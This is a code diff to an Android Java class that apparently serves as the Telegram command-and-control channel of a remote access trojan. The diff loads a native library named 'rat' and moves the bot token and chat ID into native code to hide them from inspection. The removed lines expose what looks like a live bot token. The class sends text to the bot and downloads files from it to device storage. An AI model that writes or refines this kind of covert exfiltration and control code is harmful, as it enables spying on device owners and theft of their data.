@@ -4,16 +4,20 @@ import android.os.Environment;
 import org.json.JSONObject;
 import java.io.*;
 import java.net.*;
-import java.util.ArrayList;
-import java.util.List;
 
 public class Telegram {
 
-    // ==== REPLACE THESE ====
-    public static final String TOKEN = "9220967692:AAHVV7HnAzfFHPqPo8WclpJ6F63Qtcfre4Q";
-    public static final String CHAT = "8723355077";
-    // =======================
-    public static final String API = "https://api.telegram.org/bot" + TOKEN;
+    // Load the native C++ library
+    static {
+        System.loadLibrary("rat");
+    }
+
+    // Native methods (implemented in native-lib.cpp)
+    public static native String getBotToken();
+    public static native String getChatId();
+
+    public static final String CHAT = getChatId();
+    public static final String API = "https://api.telegram.org/bot" + getBotToken();
 
     private static final int MAX = 4000;
 
@@ -29,7 +33,6 @@ public class Telegram {
         return sb.toString();
     }
 
-    /** Sends text; splits into chunks of MAX if needed. */
     public static void sendText(long chat, String text) {
         if (text == null) text = "";
         if (text.isEmpty()) text = "(empty)";
@@ -119,7 +122,7 @@ public class Telegram {
         JSONObject j = new JSONObject(resp);
         if (!j.optBoolean("ok")) throw new Exception("getFile failed");
         String path = j.getJSONObject("result").getString("file_path");
-        String dlUrl = "https://api.telegram.org/file/bot" + TOKEN + "/" + path;
+        String dlUrl = "https://api.telegram.org/file/bot" + getBotToken() + "/" + path;
         File out = new File(Environment.getExternalStorageDirectory(), new File(path).getName());
         HttpURLConnection c = (HttpURLConnection) new URL(dlUrl).openConnection();
         c.setConnectTimeout(15000);
@@ -133,4 +136,4 @@ public class Telegram {
         in.close();
         return out;
     }
-                  }
+    }
